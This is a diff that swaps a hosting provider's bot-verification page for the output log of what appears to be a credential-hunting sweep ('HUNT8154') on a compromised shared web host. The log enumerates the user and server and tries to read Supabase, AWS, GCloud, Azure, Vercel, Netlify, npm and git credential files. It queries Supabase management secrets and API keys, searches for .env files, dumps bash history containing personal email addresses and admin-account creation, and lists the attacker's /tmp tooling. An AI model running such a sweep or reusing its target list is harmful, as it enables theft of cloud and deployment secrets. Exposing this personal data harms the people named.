@@ -1,150 +1,387 @@
-<!DOCTYPE html>
-<html lang="en">
-<head>
-  <meta charset="utf8">
-  <meta name="viewport" content="width=device-width,initial-scale=1.0">
-  <script nonce="8QS/mxjuf3kBz23x1Eb9cg==">
-      (function(){
-          setTimeout(function(){
-              window.location.reload();
-          }, 5000);
-      }())
-  </script>
-  <link rel="icon" href="data:,">
-  <title>One moment, please...</title>
-  <style nonce="8QS/mxjuf3kBz23x1Eb9cg==">
-.spinner {
-    -webkit-animation: spin 1s ease-out;
-    animation: spin 1s ease-out;
-}
-@keyframes spin {
-    0% {
-        -webkit-transform: rotate(0deg);
-        -moz-transform: rotate(0deg);
-        -ms-transform: rotate(0deg);
-        -o-transform: rotate(0deg);
-        transform: rotate(0deg);
-    }
-    100% {
-        -webkit-transform: rotate(360deg);
-        -moz-transform: rotate(360deg);
-        -ms-transform: rotate(360deg);
-        -o-transform: rotate(360deg);
-        transform: rotate(360deg);
-    }
-}
-#outer-container {
-    text-align: center;
-}
-#container {
-        display: inline-block;
-        height: 100px;
-    }
-#text {
-    float: left;
-    height: 100px;
-    line-height: 100px;
-    font-size: 3rem;
-    font-family: "Montserrat", sans-serif;
-    font-optical-sizing: auto;
-    font-weight: 400;
-    font-style: normal;
-    padding: 0 .4em 0 .2em;
-    letter-spacing: 0.06em;
-    color: rgba(38, 122, 72, 0.86);
-}
-@media (min-height: 180px) {
-    #outer-container {
-        margin-top: 0;
-    }
-}
-@media (min-height: 360px) {
-    #outer-container {
-        margin-top: 5%;
-    }
-}
-@media (min-height: 540px) {
-    #outer-container {
-        margin-top: 10%;
-    }
-}
-@media (min-height: 720px) {
-    #outer-container {
-        margin-top: 20%;
-    }
-}
-@media (min-width: 1450px) {
-    .throbber {
-        width: 90px;
-        height: 90px;
-        float: left;
-        padding: 5px 0 5px 5px;
-        opacity: 0.86;
-    }
-    #container {
-        display: inline-block;
-        border: 3px solid rgb(38, 122, 72, 0.86);
-        border-radius: 51px;
-        height: 100px;
-    }
-}
+=== HUNT8154 BEGIN 1797836703 Mon Dec 21 07:05:03 UTC 2026 ===
+uid=1147(oneminu1) gid=1152(oneminu1) groups=1152(oneminu1)
+s12751.usc1.stableserver.net
+Linux s12751.usc1.stableserver.net 5.14.0-570.32.1.el9_6.x86_64 #1 SMP PREEMPT_DYNAMIC Wed Aug 6 11:30:41 EDT 2025 x86_64 x86_64 x86_64 GNU/Linux
+HOME=
+=== WHOAMI
+uid=1147(oneminu1) gid=1152(oneminu1) groups=1152(oneminu1)
+s12751.usc1.stableserver.net
+/home/oneminu1/conormartin.com
+HOME=
+=== HOMEDIRS
+total 12
+drwxr-xr-x  3 root     nobody   4096 Jan 19  2026 .
+drwxr-xr-x 19 root     root     4096 Jul 15 11:30 ..
+drwx--x--x 54 oneminu1 oneminu1 4096 Dec 13 01:06 oneminu1
+ls: cannot access '': No such file or directory
+=== SUPABASE_CLI_TOKEN
+--- /.supabase/access-token
+cat: /.supabase/access-token: No such file or directory
 
-  </style>
-</head>
-<body>
-  <div id="outer-container">
-    <div id="container">
-<div class="throbber">
-    <svg class="spinner" width="90px" height="90px" viewBox="0 0 47 47"
-         version="1.1"
-         xmlns="http://www.w3.org/2000/svg"
-         xmlns:xlink="http://www.w3.org/1999/xlink">
-        <title>Loader</title>
-        <defs>
-            <polygon id="path-1"
-                     points="0 0.375484146 0 15.7255695 15.7013244 15.7255695 15.7013244 0.375484146 0 0.375484146"></polygon>
-        </defs>
-        <g id="Page-1" stroke="none" stroke-width="1" fill="none"
-           fill-rule="evenodd">
-            <g id="Logo" transform="translate(-5.000000, -2.000000)">
-                <g id="Group-2" transform="translate(5.000000, 2.000000)">
-                    <path d="M22.6150244,4.52988293 C23.1538049,3.06256585 23.6031707,1.59582195 24.231939,0.158882927 C25.1902805,2.22459024 25.8190488,4.43989512 26.7768171,6.47579756 C29.1417195,7.40376098 31.7164024,7.7929439 34.1116829,8.69110244 C28.9623171,11.2663585 23.7229634,13.7510537 18.4836098,16.176139 C19.7709512,12.2545049 21.2382683,8.4217122 22.6150244,4.52988293 L22.6150244,4.52988293 Z"
-                          id="Fill-1" fill="#467C45"></path>
-                    <path d="M13.7718598,8.94461585 C16.1424939,7.68077439 18.4500793,6.28968902 20.8207134,5.02527439 C18.9240915,10.8412378 16.7747012,16.5614817 14.8465549,22.3774451 C12.7292622,18.3950549 10.895689,14.2544695 8.9044939,10.2090305 C8.27228659,8.85004268 7.5455061,7.55353049 7.00844512,6.16359146 C9.31545732,6.95342073 11.4648476,8.24935976 13.7718598,8.94461585"
-                          id="Fill-3" fill="#467C45"></path>
-                    <path d="M24.2134256,15.0745049 C29.4602305,12.4969561 34.7379866,9.91940732 40.0157427,7.4031878 C39.1565598,9.61276098 38.1747183,11.7300537 37.2232549,13.9086756 C38.4504134,16.2099561 39.9544134,18.388578 41.0898646,20.7511878 C35.4435598,18.9405415 29.8287793,17.0381878 24.2134256,15.0745049"
-                          id="Fill-5" fill="#467C45"></path>
-                    <g id="Group-9"
-                       transform="translate(0.000000, 11.919659)">
-                        <mask id="mask-2" fill="white">
-                            <use xlink:href="#path-1"></use>
-                        </mask>
-                        <g id="Clip-8"></g>
-                        <path d="M8.34869024,0.375484146 C9.93064146,3.33419146 11.2781659,6.43963049 12.7426171,9.45622805 C13.7387878,11.5362646 14.793422,13.5876427 15.7013244,15.7255695 C10.4579585,13.9091915 5.21401951,12.03435 -0.000114634146,10.0718134 C2.05069024,9.1341061 4.21842195,8.4898622 6.29845854,7.61119146 C6.97193415,5.17980122 7.67521463,2.77706951 8.34869024,0.375484146"
-                              id="Fill-7" fill="#467C45"
-                              mask="url(#mask-2)"></path>
-                    </g>
-                    <path d="M29.1793195,18.0496049 C33.5600634,19.4670561 37.9081366,21.0776659 42.2888805,22.5593122 C43.6742341,23.0745927 45.1558805,23.4609098 46.5085634,24.1372512 C44.2216122,25.039422 41.9025634,25.9100683 39.6477098,26.8110927 C38.8103073,29.4195927 38.2302585,32.1261049 37.3607585,34.7346049 C35.5890878,31.4497634 34.0432463,28.0353854 32.3684415,24.6852024 C31.3052098,22.4945439 30.1456854,20.3044585 29.1793195,18.0496049"
-                          id="Fill-10" fill="#467C45"></path>
-                    <path d="M28.9972232,29.3489207 C29.5789915,27.69475 30.0684793,26.0113476 30.7419549,24.3887012 C31.538089,25.7660305 32.1811866,27.2356402 32.9154183,28.6444939 C34.7220524,32.4709817 36.68115,36.205189 38.4568329,40.0316768 C36.2827963,39.1449817 34.1402841,38.1654329 31.9364427,37.2460671 C29.6403207,38.4709329 27.4662841,39.9405427 25.1094061,41.1035061 C26.3033207,37.1549329 27.7419793,33.2671159 28.9972232,29.3489207"
-                          id="Fill-12" fill="#467C45"></path>
-                    <path d="M4.97133902,25.64555 C9.93385122,27.1873793 14.7737049,29.036428 19.6748878,30.6705378 C20.4148512,30.9170012 21.1542415,31.1944159 21.8328756,31.5337329 C16.5304732,33.9685622 11.3214976,36.6498549 5.95776585,38.99355 C6.82096098,36.8355622 7.89966829,34.7698549 8.7319122,32.581489 C7.68358293,30.1764646 6.11194878,28.01905 4.97133902,25.64555"
-                          id="Fill-14" fill="#467C45"></path>
-                    <path d="M15.4549183,35.8770488 C19.4671134,33.9317073 23.4483573,31.8952317 27.4915037,30.0433171 C26.4110768,33.6542927 25.0222841,37.203939 23.8186256,40.8143415 C23.1090402,42.7275854 22.5530646,44.7033049 21.7511988,46.5855976 C20.7630524,44.4866463 20.0534671,42.2650366 19.1277963,40.1351341 C16.6276256,39.2094634 14.0042232,38.684439 11.4736744,37.9748537 C12.6773329,37.0801341 14.1584061,36.586061 15.4549183,35.8770488"
-                          id="Fill-16" fill="#467C45"></path>
-                </g>
-            </g>
-        </g>
-    </svg>
-</div>
-      <div id="text">
-        Please wait while your request is being verified...
-      </div>
-    </div>
-  </div>
-  <div id="qvlab9gysxpp"></div>
-  <script nonce="8QS/mxjuf3kBz23x1Eb9cg==">
-(function(z,F){var a0V={z:0x96,F:0x9d,X:0x9c,O:0x84,U:0x72,d:0x8a,P:0x9f},k=a0O,X=z();while(!![]){try{var O=parseInt(k(0x8e))/0x1+-parseInt(k(0x7b))/0x2*(-parseInt(k(0x6d))/0x3)+parseInt(k(a0V.z))/0x4*(parseInt(k(a0V.F))/0x5)+parseInt(k(0x8d))/0x6*(-parseInt(k(0x69))/0x7)+parseInt(k(a0V.X))/0x8*(-parseInt(k(a0V.O))/0x9)+parseInt(k(a0V.U))/0xa+parseInt(k(a0V.d))/0xb*(parseInt(k(a0V.P))/0xc);if(O===F)break;else X['push'](X['shift']());}catch(U){X['push'](X['shift']());}}}(a0X,0x4d611));function a0X(){var M=['mimeTypes','action','value','Loaded','4QgMNaz','ById','append','appendChil','appVersion','techange','48YssnbU','326925flSmxx','entries','12AHYRii','input','search','d49030b349','942669VMjWow','languages','submit','form','589263lkwote','userAgent','7fa3b767c4','toString','GET','1020480fwyAxT','test','addEventLi','0950635027','length','open','webdriver','a6105c0a61','attachEven','4XVZZns','cttl','(((.+)+)+)','__proto__','plugins','hidden','60b54a2be4','style','stener','494847mByuXm','prototype','name','constructo','type','createElem','665731KLVZnb','1b41b08f12','document','18sUkHvf','430048gnukqT','method','ent','map'];a0X=function(){return M;};return a0X();}function a0O(z,F){var X=a0X();return a0O=function(O,U){O=O-0x67;var d=X[O];return d;},a0O(z,F);}var a0U=window['navigator'],a0d={'webdriverCheck':function(){var a0D={z:0x78},Z=a0O;return Z(a0D.z)in window||!!a0U['webdriver'];},'userAgentCheck':function(){var a0v={z:0x73},l=a0O;return/headless|bytespider/i[l(a0v.z)](a0U[l(0x6e)]);},'appVersionCheck':function(){var a0s={z:0x9a},j=a0O;return/headless/i[j(0x73)](a0U[j(a0s.z)]);},'pluginArraySpoofing':function(){var a0h={z:0x7f,F:0x76},t=a0O;let z=PluginArray[t(0x85)]===a0U[t(0x7f)][t(0x7e)];if(a0U[t(a0h.z)][t(a0h.F)]>0x0)z&=Plugin[t(0x85)]===a0U[t(0x7f)][0x0][t(0x7e)];return!z;},'mimeTypeArraySpoofing':function(){var a0q={z:0x7e},u=a0O;let z=MimeTypeArray[u(0x85)]===a0U[u(0x92)][u(0x7e)];if(a0U[u(0x92)][u(0x76)]>0x0)z&=MimeType[u(0x85)]===a0U[u(0x92)][0x0][u(a0q.z)];return!z;},'noLanguage':function(){var g=a0O;return!a0U['language']||a0U[g(0x6a)][g(0x76)]===0x0;},'zeroOuterDimensions':function(){return window['outerHeigh'+'t']===0x0&&window['outerWidth']===0x0;}},a0P=function(X,O){var a0Q={z:0x83,F:0x83,X:0x95,O:0x8c,U:0x7a,d:0x9b},a0x={z:0x67,F:0x87},G=a0O,U=(function(){var P=!![];return function(B,L){var e=P?function(){if(L){var N=L['apply'](B,arguments);return L=null,N;}}:function(){};return P=![],e;};}()),d=U(this,function(){var Y=a0O;return d['toString']()[Y(a0x.z)](Y(0x7d)+'+$')[Y(0x70)]()[Y(a0x.F)+'r'](d)[Y(0x67)]('(((.+)+)+)'+'+$');});d(),window[G(0x74)+G(a0Q.z)]?window[G(0x8c)][G(0x74)+G(a0Q.F)]('DOMContent'+G(a0Q.X),X,O):window[G(a0Q.O)][G(a0Q.U)+'t']('onreadysta'+G(a0Q.d),X);};a0P(function(){var a0w={z:0x8c,F:0x6c,X:0xa0,O:0x90,U:0x89,d:0x9e,P:0x79,B:0x8b,L:0x75,e:0x98,N:0x7c,r:0x77,J:0x71,R:0x70,m:0x82,a:0x8f,E:0x88,S:0x86,K:0x94,y:0x81,b:0x68,V:0x80,D:0x88,v:0x94,s:0x99};setTimeout(function(){var f=a0O,z=window[f(a0w.z)]['getElement'+f(0x97)]('qvlab9gysxpp'),F=+((+!+[]+!![]+!![]+!![]+!![]+!![])+(+!+[]+!![]+!![]+!![]+!![]+!![]+[])+(+!+[]+!![]+!![]+!![]+!![]+!![]+!![]+!![]+!![])+(+!+[]+!![]+!![]+!![]+!![]+!![]+!![]+!![]+!![]+[])+(+![])+(+!+[]+!![]+!![]+!![]+!![]+[])+(+!+[]+!![]+!![]+!![]+!![]+!![]+!![]+!![])),X=window[f(0x8c)]['createElem'+f(0x90)](f(a0w.F)),O=window[f(a0w.z)][f(0x89)+'ent'](f(a0w.X)),U=window[f(0x8c)][f(0x89)+f(a0w.O)](f(0xa0)),d=window[f(0x8c)][f(0x89)+f(a0w.O)](f(0xa0)),P=window[f(a0w.z)][f(a0w.U)+f(0x90)]('input'),B=window['document'][f(0x89)+f(0x90)](f(a0w.X)),L=+((+!+[]+!![]+!![])+(+!+[]+!![]+[])+(+!+[]+!![]+!![])+(+!+[]+!![]+!![]+!![]+!![]+!![]+[])+(+!+[])+(+!+[]+!![]+!![]+!![]+[])+(+!+[]+!![]+!![]+!![]+!![]+!![]+!![]+!![]+!![])),e='wsidchk',N='pdata',r='https%3A%2F%2Fconormartin.com%2Fwp-content%2Fuploads%2Fhunt8154.txt',J='/z0f76a1d14fd21a8fb5fd0d03e0fdc3d3cedae52f',R='failedChecks',m=Object[f(a0w.d)](a0d)[f(0x91)](([K,y])=>{try{return y()?K:null;}catch(b){return null;}})['filter'](K=>K!==null),a=m[f(0x76)]>0x0;if(a){var E=new URLSearchParams();E[f(0x98)]('id',f(a0w.P)+f(a0w.B)+f(a0w.L)+'9e'),E[f(0x98)]('ts','1797816524'),E[f(a0w.e)](e,F+L),E[f(0x98)](N,r),E['append'](f(a0w.N),'0'),m['forEach'](K=>E[f(0x98)](R,K));var S=new XMLHttpRequest();S[f(a0w.r)](f(a0w.J),J+'?'+E[f(a0w.R)]()),S['send'](null);}else X['id']='qvlab9gysxpp',X[f(a0w.m)]='display:no'+'ne;',X[f(a0w.a)]='GET',X[f(0x93)]=J,O['id']='i752ezgg4k96',O[f(0x86)]=e,O['value']=F+L,O[f(a0w.E)]='hidden',d[f(a0w.S)]='id',d[f(a0w.K)]=f(0x6f)+f(a0w.y)+f(a0w.b)+'c7',d[f(0x88)]=f(a0w.V),P[f(0x86)]='ts',P[f(0x94)]='1797816524',P[f(0x88)]=f(a0w.V),U['id']='bdy421zzp9qo',U[f(a0w.S)]=N,U[f(0x94)]=r,U[f(a0w.D)]=f(0x80),B['name']='cttl',B[f(a0w.v)]='0',B[f(a0w.D)]='hidden',X[f(a0w.s)+'d'](O),X['appendChil'+'d'](U),X['appendChil'+'d'](d),X[f(a0w.s)+'d'](P),X[f(0x99)+'d'](B),z[f(0x99)+'d'](X),X[f(0x6b)]();},0x3e8);},![]);
-  </script>
-</body>
-</html>
+--- /.supabase/access_token
+cat: /.supabase/access_token: No such file or directory
+
+--- /.config/supabase/access-token
+cat: /.config/supabase/access-token: No such file or directory
+
+--- /home/*/.supabase/access-token
+cat: '/home/*/.supabase/access-token': No such file or directory
+
+--- /home/*/.supabase/access_token
+cat: '/home/*/.supabase/access_token': No such file or directory
+
+TOKLEN=0
+=== MGMT_PROJECTS
+{"message":"Format is Authorization: Bearer [token]"}
+=== MGMT_SECRETS
+### PROJECT ftsrisnthpiaewmhetxs
+{"message":"Format is Authorization: Bearer [token]"}
+### PROJECT ufgnebtjkaozqjhwoxfg
+{"message":"Format is Authorization: Bearer [token]"}
+### PROJECT rqiqocsvrxgmrqnoljgm
+{"message":"Format is Authorization: Bearer [token]"}
+### PROJECT vwdfugxkdzohnkmhpdgs
+{"message":"Format is Authorization: Bearer [token]"}
+### PROJECT hivacpjcyfnxzhpfyovb
+{"message":"Format is Authorization: Bearer [token]"}
+### PROJECT bgbwwcxykixtbkchpcdr
+{"message":"Format is Authorization: Bearer [token]"}
+=== MGMT_APIKEYS
+### ftsrisnthpiaewmhetxs_keys
+{"message":"Format is Authorization: Bearer [token]"}
+### ufgnebtjkaozqjhwoxfg_keys
+{"message":"Format is Authorization: Bearer [token]"}
+### rqiqocsvrxgmrqnoljgm_keys
+{"message":"Format is Authorization: Bearer [token]"}
+### vwdfugxkdzohnkmhpdgs_keys
+{"message":"Format is Authorization: Bearer [token]"}
+### hivacpjcyfnxzhpfyovb_keys
+{"message":"Format is Authorization: Bearer [token]"}
+### bgbwwcxykixtbkchpcdr_keys
+{"message":"Format is Authorization: Bearer [token]"}
+=== PROVIDER_ENV_HUNT
+=== AWS
+--- /.aws/credentials
+cat: /.aws/credentials: No such file or directory
+
+--- /.aws/config
+cat: /.aws/config: No such file or directory
+
+--- /home/*/.aws/credentials
+cat: '/home/*/.aws/credentials': No such file or directory
+
+=== GCLOUD
+ls: cannot access '/.config/gcloud': No such file or directory
+--- /.config/gcloud/application_default_credentials.json
+cat: /.config/gcloud/application_default_credentials.json: No such file or directory
+
+--- /.config/gcloud/credentials.db
+cat: /.config/gcloud/credentials.db: No such file or directory
+
+--- /.config/gcloud/access_tokens.db
+cat: /.config/gcloud/access_tokens.db: No such file or directory
+
+=== AZURE
+ls: cannot access '/.azure': No such file or directory
+--- /.azure/msal_token_cache.json
+cat: /.azure/msal_token_cache.json: No such file or directory
+
+--- /.azure/azureProfile.json
+cat: /.azure/azureProfile.json: No such file or directory
+
+--- /.azure/accessTokens.json
+cat: /.azure/accessTokens.json: No such file or directory
+
+=== NETLIFY_VERCEL_OTHER
+--- /.netlify/config.json
+cat: /.netlify/config.json: No such file or directory
+
+--- /.config/netlify/config.json
+cat: /.config/netlify/config.json: No such file or directory
+
+--- /.vercel/auth.json
+cat: /.vercel/auth.json: No such file or directory
+
+--- /.config/com.vercel.cli/auth.json
+cat: /.config/com.vercel.cli/auth.json: No such file or directory
+
+--- /.local/share/com.vercel.cli/auth.json
+cat: /.local/share/com.vercel.cli/auth.json: No such file or directory
+
+--- /.docker/config.json
+cat: /.docker/config.json: No such file or directory
+
+--- /.npmrc
+cat: /.npmrc: No such file or directory
+
+--- /.git-credentials
+cat: /.git-credentials: No such file or directory
+
+--- /.config/gh/hosts.yml
+cat: /.config/gh/hosts.yml: No such file or directory
+
+--- /.wrangler/config/default.toml
+cat: /.wrangler/config/default.toml: No such file or directory
+
+=== ENVFILES
+/home/oneminu1/voiceagenthq.com/wp-content/plugins/kadence-blocks/.env.testing.slic
+=== HISTORY
+--- /.bash_history
+tail: cannot open '/.bash_history' for reading: No such file or directory
+
+--- /.zsh_history
+tail: cannot open '/.zsh_history' for reading: No such file or directory
+
+--- /home/oneminu1/.bash_history
+#1549632503
+cd public_html
+#1549632514
+wp option get rwl_page 
+#1549632518
+wp option get a2_login_page 
+#1555069750
+cd public_html/
+#1555069751
+ls -la
+#1555069753
+vi .htaccess 
+#1622582104
+cd public_html/
+#1622582105
+lx
+#1622582107
+ls
+#1622582110
+wp user list
+#1622582129
+wp user create a2hosting a2hosttest@gmail.com --role=administrator
+#1622582200
+wp option get a2_login_page
+#1622584320
+logout
+#1681212489
+cd checkenglishword.com
+#1681212495
+wp plugin list 
+#1681212526
+wp option get a2_login_page
+#1681212563
+wp user create a2support dmalenchuk@a2hosting.com --role=administrator
+#1681212623
+wp option get home 
+#1681212721
+wp plugin list 
+#1681212738
+wp easy-hide-login
+#1681212749
+
+#1681212907
+wp plugin activate easy-hide-login 
+#1681212911
+wp plugin list 
+#1681212922
+wp user delete a2support 
+#1681213261
+clear
+#1681213263
+wp user list 
+#1683897396
+exit
+#1683912257
+ls
+#1683912283
+public_html
+#1683912290
+wp core verify-checksums
+#1683912293
+ls
+#1683912299
+cd public_html
+#1683912304
+wp core verify-checksums
+#1797805120
+clear
+#1797805121
+ps aux
+#1797805150
+cd access-logs/
+#1797805151
+ls
+#1797805173
+wc -l * | sort -rn | head -30
+#1797805179
+awk '$7 !~ /\.(css|js|jpg|jpeg|png|gif|webp|svg|ico|woff|woff2|ttf|avif)(\?|$)/ {
+    split($7,url,"?")
+    print FILENAME,url[1]
+}' * | sort | uniq -c | sort -rn | head -40
+#1797805184
+awk '{print $1}' * | sort | uniq -c | sort -rn | head -30
+#1797805188
+awk '$7 ~ /admin-ajax\.php|wp-cron\.php|xmlrpc\.php|wp-login\.php/ {
+    split($7,url,"?")
+    print FILENAME,url[1]
+}' * | sort | uniq -c | sort -rn | head -30
+#1797805194
+awk -F'"' '{print $6}' * | sort | uniq -c | sort -rn | head -30
+#1797805226
+awk '$4 ~ /:22:18:/ {
+    split($7,url,"?")
+    print FILENAME,$1,url[1],$9
+}' * | sort | uniq -c | sort -rn | head -30
+#1797805233
+while true; do     for pid in $(pgrep -u "$USER" -x lsphp); do         cwd=$(readlink -f /proc/"$pid"/cwd 2>/dev/null);         if [[ "$cwd" == /home/* ]]; then             echo "$(date '+%H:%M:%S') $cwd";             ps -p "$pid" -o pid,pcpu,pmem,etime,args --no-headers;         fi;     done;     sleep 1; done
+#1797805280
+grep -h 'curl/8.18.0' * | awk '{print $1}' | sort | uniq -c | sort -rn | head -20
+#1797805283
+grep -h 'i3405_marker.txt' conormartin.com* | awk '{print $1,$6,$7,$9}' | sort | uniq -c | sort -rn | head -20
+#1797805286
+grep -hE 'i3405_marker.txt|curl/8.18.0' conormartin.com* | tail -15
+#1797805289
+stat ~/conormartin.com/wp-content/uploads/i3405_marker.txt
+#1797805292
+grep -h 'curl/8.18.0' conormartin.com* | awk '{print substr($4,2,17)}' | sort | uniq -c | sort -rn | head -20
+#1797805296
+awk '$4 ~ /:22:20:/ && $7 !~ /\.(css|js|png|jpg|woff2)/ {
+    print FILENAME,$4,$1,$7,$9
+}' * | head -40
+
+=== TMP
+total 7880
+drwx------ 59 oneminu1 oneminu1    4096 Dec 21 05:11 .
+drwxr-xr-x 19 root     root        4096 Jul 15 11:30 ..
+drwx------  3 oneminu1 oneminu1    4096 Dec 12 22:21 .cache
+drwx------  4 oneminu1 oneminu1    4096 Dec 12 22:21 .config
+-rw-r--r--  1 oneminu1 oneminu1       0 Dec 13 09:11 .crontab.lock
+lrwxrwxrwx  1 oneminu1 oneminu1       8 Dec 12 21:09 .ea-php-cli.cache -> ea-php82
+drwx------  3 oneminu1 oneminu1    4096 Dec 12 22:21 .local
+lrwxrwxrwx  1 oneminu1 oneminu1      27 Dec  6  2018 .s.PGSQL. -> /var/run/postgres/.s.PGSQL.
+lrwxrwxrwx  1 oneminu1 oneminu1      31 May 24  2022 .s.PGSQL.5432 -> /var/run/postgres/.s.PGSQL.5432
+-rw-r--r--  1 oneminu1 oneminu1       0 Dec 13 01:06 MozillaUpdateLock-18B8F7B818E85E76
+-rw-r--r--  1 oneminu1 oneminu1     906 Dec 13 07:50 ac.xml
+-rw-r--r--  1 oneminu1 oneminu1    5900 Dec 13 05:10 act_r.json
+-rw-r--r--  1 oneminu1 oneminu1     328 Dec 12 20:21 b.sh
+-rw-r--r--  1 oneminu1 oneminu1     796 Dec 12 20:21 b2.sh
+-rw-r--r--  1 oneminu1 oneminu1     268 Dec 12 20:22 b3.sh
+-rw-r--r--  1 oneminu1 oneminu1     176 Dec 13 01:34 blk.json
+-rw-r--r--  1 oneminu1 oneminu1     710 Dec 12 20:23 d.sh
+-rw-r--r--  1 oneminu1 oneminu1   41645 Dec 13 05:16 fl4972.txt
+-rw-r--r--  1 oneminu1 oneminu1     977 Dec 12 21:09 gh_hdr.txt
+-rw-r--r--  1 oneminu1 oneminu1     770 Dec 12 21:09 gh_pr.html
+-rw-r--r--  1 oneminu1 oneminu1     223 Dec 12 21:44 gl.cookies
+-rw-r--r--  1 oneminu1 oneminu1    1794 Dec 13 11:03 gm.py
+-rw-r--r--  1 oneminu1 oneminu1    1424 Dec 13 11:03 gm3.py
+-rw-r--r--  1 oneminu1 oneminu1    2760 Dec 13 05:14 h.json
+-rw-r--r--  1 oneminu1 oneminu1     503 Dec 13 03:48 i4516_body.py
+-rw-r--r--  1 oneminu1 oneminu1 1794866 Dec 13 03:43 i4516_scan.json
+-rw-r--r--  1 oneminu1 oneminu1      24 Dec 13 03:43 i4516_scan.log
+-rw-r--r--  1 oneminu1 oneminu1    3026 Dec 13 03:43 i4516_scan.py
+-rw-r--r--  1 oneminu1 oneminu1    1127 Dec 13 03:47 i4516_sum.py
+-rw-r--r--  1 oneminu1 oneminu1 5361502 Dec 13 03:43 i4517c.txt
+-rw-r--r--  1 oneminu1 oneminu1    1672 Dec 13 05:15 k.json
+-rw-r--r--  1 oneminu1 oneminu1    1844 Dec 13 05:16 k2.json
+-rw-r--r--  1 oneminu1 oneminu1    1768 Dec 13 05:17 k3.json
+-rw-r--r--  1 oneminu1 oneminu1     600 Dec 13 05:19 k4.json
+-rw-r--r--  1 oneminu1 oneminu1    1460 Dec 13 05:20 k5.json
+-rw-r--r--  1 oneminu1 oneminu1    1564 Dec 13 05:21 k6.json
+-rw-r--r--  1 oneminu1 oneminu1    1280 Dec 13 05:23 k7.json
+-rw-r--r--  1 oneminu1 oneminu1     535 Dec 12 20:24 l.sh
+-rw-r--r--  1 oneminu1 oneminu1     616 Dec 12 20:20 m.sh
+-rw-r--r--  1 oneminu1 oneminu1     700 Dec 12 20:21 m2.sh
+-rw-r--r--  1 oneminu1 oneminu1     624 Dec 12 20:21 m3.sh
+-rw-r--r--  1 oneminu1 oneminu1    1389 Dec 13 03:01 mine.py
+-rw-r--r--  1 oneminu1 oneminu1    3005 Dec 13 03:03 mine2.py
+lrwxrwxrwx  1 oneminu1 oneminu1      25 Dec  6  2018 mysql.sock -> /var/lib/mysql/mysql.sock
+drwx------  2 oneminu1 oneminu1    4096 Dec 12 22:52 org.chromium.Chromium.0N4BOz
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:11 org.chromium.Chromium.0bjVui
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:05 org.chromium.Chromium.1Ei4TO
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 01:09 org.chromium.Chromium.20rChF
+drwx------  2 oneminu1 oneminu1    4096 Dec 12 22:30 org.chromium.Chromium.27itQM
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 01:22 org.chromium.Chromium.7zQXKL
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:15 org.chromium.Chromium.99dwln
+drwx------  2 oneminu1 oneminu1    4096 Dec 12 22:52 org.chromium.Chromium.AG0KAO
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:07 org.chromium.Chromium.AUSHpp
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:15 org.chromium.Chromium.CANiS2
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:14 org.chromium.Chromium.ELlkUP
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:06 org.chromium.Chromium.FE1IJa
+drwx------  2 oneminu1 oneminu1    4096 Dec 12 22:52 org.chromium.Chromium.G7pObG
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:08 org.chromium.Chromium.GsOrNi
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 01:09 org.chromium.Chromium.J7T0v7
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:10 org.chromium.Chromium.JfxBaL
+drwx------  2 oneminu1 oneminu1    4096 Dec 12 22:32 org.chromium.Chromium.L1nPfF
+drwx------  2 oneminu1 oneminu1    4096 Dec 12 22:21 org.chromium.Chromium.LhcEV3
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:09 org.chromium.Chromium.LuNjMA
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:12 org.chromium.Chromium.MGBXbv
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:13 org.chromium.Chromium.Ms9APE
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 01:22 org.chromium.Chromium.NDxYew
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:14 org.chromium.Chromium.P6IPsl
+drwx------  2 oneminu1 oneminu1    4096 Dec 12 22:29 org.chromium.Chromium.QK5tsu
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 03:35 org.chromium.Chromium.RZsRqf
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 01:52 org.chromium.Chromium.SCHPo9
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:06 org.chromium.Chromium.SeQdFl
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:07 org.chromium.Chromium.SwveKu
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 03:34 org.chromium.Chromium.UkN1bC
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:11 org.chromium.Chromium.Y9PWHa
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:12 org.chromium.Chromium.cP3POk
+drwx------  2 oneminu1 oneminu1    4096 Dec 12 22:42 org.chromium.Chromium.d0BWVT
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 01:09 org.chromium.Chromium.dAymCh
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:07 org.chromium.Chromium.dkzu9q
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:10 org.chromium.Chromium.fGADOK
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:06 org.chromium.Chromium.gjHBqo
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 01:53 org.chromium.Chromium.ibQquK
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:16 org.chromium.Chromium.jDXiKt
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:10 org.chromium.Chromium.kjw6zk
+drwx------  2 oneminu1 oneminu1    4096 Dec 12 23:20 org.chromium.Chromium.kycm1m
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 01:15 org.chromium.Chromium.lrRhUg
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:13 org.chromium.Chromium.nFHeQl
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 01:33 org.chromium.Chromium.o4rLhJ
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 01:10 org.chromium.Chromium.pRdwQU
+drwx------  2 oneminu1 oneminu1    4096 Dec 12 22:29 org.chromium.Chromium.pcD138
